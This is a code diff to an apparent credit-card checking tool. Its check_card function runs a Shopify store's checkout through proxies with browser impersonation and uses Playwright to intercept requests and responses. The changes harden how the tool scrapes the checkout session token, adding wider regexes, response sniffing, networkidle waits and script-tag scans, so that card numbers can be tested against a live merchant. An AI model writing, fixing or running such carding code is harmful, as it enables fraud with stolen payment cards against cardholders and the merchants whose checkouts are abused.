@@ -101,15 +101,36 @@ def classify(typename, reason=None):
     return "ERROR", t
 
 def extract_session_token(html: str):
+    # Direct match anywhere in HTML
     m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', html)
     if m:
         return m.group(1)
-    m = re.search(r'__remixContext\s*=\s*(\{.{0,12000}?\});', html, re.S)
+    # Wider remix context block — up to 50k chars
+    m = re.search(r'__remixContext\s*=\s*(\{.{0,50000}?\})\s*;', html, re.S)
     if m:
         m2 = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', m.group(1))
         if m2:
             return m2.group(1)
+    # Script tag data blobs
+    for block in re.findall(r'<script[^>]*>(.*?)</script>', html, re.S):
+        m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', block)
+        if m:
+            return m.group(1)
     return None
+
+def extract_token_from_gql_response(body: str):
+    """Parse sessionToken from a Shopify GQL JSON response body."""
+    try:
+        data = json.loads(body)
+        raw = json.dumps(data)
+        m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', raw)
+        if m:
+            return m.group(1)
+    except Exception:
+        pass
+    # Fallback: regex directly on raw body string
+    m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', body)
+    return m.group(1) if m else None
 
 def extract_checkout_token(url: str):
     m = re.search(r"/checkouts/cn/([A-Za-z0-9_-]{10,})/", url)
@@ -167,7 +188,7 @@ async def check_card(cc, proxy_str=None):
         async with AsyncSession(
             impersonate=IMPERSONATE,
             proxy=proxy_url,
-            timeout=90,                  # bumped to 90s — residential proxies are slow
+            timeout=90,
         ) as s:
 
             r = await s.get(f"{SHOP_BASE}/cart", headers=HEADERS_BASE)
@@ -257,26 +278,53 @@ async def check_card(cc, proxy_str=None):
 
             page = await context.new_page()
 
+            # ── RESPONSE interception: catch sessionToken from GQL response bodies ──
+            async def handle_response(response):
+                nonlocal session_token
+                if session_token:
+                    return
+                try:
+                    url = response.url
+                    if "unstable/graphql" in url or "checkouts" in url:
+                        body = await response.text()
+                        tok = extract_token_from_gql_response(body)
+                        if tok:
+                            session_token = tok
+                except Exception:
+                    pass
+
+            page.on("response", handle_response)
+
+            # ── REQUEST interception: also sniff outgoing sessionToken in request bodies ──
             async def handle_request(route, req):
                 nonlocal session_token
-                if "unstable/graphql" in req.url and req.method == "POST":
+                if not session_token:
                     try:
-                        body = req.post_data_json
-                        if body and "sessionInput" in json.dumps(body):
-                            si = body.get("variables", {}).get("input", {}).get("sessionInput", {})
-                            if si and si.get("sessionToken"):
-                                session_token = si["sessionToken"]
-                    except:
+                        if "unstable/graphql" in req.url and req.method == "POST":
+                            body = req.post_data_json
+                            if body:
+                                raw = json.dumps(body)
+                                # check outgoing sessionInput
+                                si = (body.get("variables") or {}).get("input", {}).get("sessionInput", {})
+                                if si and si.get("sessionToken"):
+                                    session_token = si["sessionToken"]
+                                # also scan raw for token
+                                if not session_token:
+                                    m = re.search(r'"sessionToken"\s*:\s*"([^"]+)"', raw)
+                                    if m:
+                                        session_token = m.group(1)
+                    except Exception:
                         pass
                 await route.continue_()
 
             await page.route("**/*", handle_request)
 
+            # ── Navigate — networkidle waits for JS to finish, not just DOM ──
             for attempt in range(3):
                 try:
                     await page.goto(
                         checkout_url_final,
-                        wait_until="domcontentloaded",
+                        wait_until="networkidle",   # was domcontentloaded — too early
                         timeout=90000,
                     )
                     break
@@ -286,9 +334,25 @@ async def check_card(cc, proxy_str=None):
                         return {"status": "ERROR", "message": f"Playwright checkout load failed: {str(e)[:200]}"}
                     await asyncio.sleep(3)
 
-            await asyncio.sleep(6)
+            # Give hydration a moment after networkidle settles
+            await asyncio.sleep(4)
 
+            # ── Fallback 1: poll window.__remixContext until hydrated ──
             if not session_token:
+                try:
+                    await page.wait_for_function(
+                        """() => {
+                            try {
+                                const ctx = window.__remixContext || window.__checkoutContext;
+                                if (!ctx) return false;
+                                return JSON.stringify(ctx).includes('"sessionToken"');
+                            } catch(e) { return false; }
+                        }""",
+                        timeout=20000,
+                    )
+                except Exception:
+                    pass  # timed out — fall through to next extraction
+
                 try:
                     session_token = await page.evaluate("""
                         () => {
@@ -300,14 +364,33 @@ async def check_card(cc, proxy_str=None):
                             } catch(e) { return null; }
                         }
                     """)
-                except:
+                except Exception:
+                    pass
+
+            # ── Fallback 2: deep scan all script tags + full HTML ──
+            if not session_token:
+                try:
+                    # Scan every script tag's textContent individually
+                    tokens = await page.evaluate("""
+                        () => {
+                            const results = [];
+                            document.querySelectorAll('script').forEach(s => {
+                                const m = (s.textContent || '').match(/"sessionToken":"([^"]+)"/);
+                                if (m) results.push(m[1]);
+                            });
+                            return results;
+                        }
+                    """)
+                    if tokens:
+                        session_token = tokens[0]
+                except Exception:
                     pass
 
             if not session_token:
                 try:
                     html = await page.content()
                     session_token = extract_session_token(html)
-                except:
+                except Exception:
                     pass
 
             await browser.close()
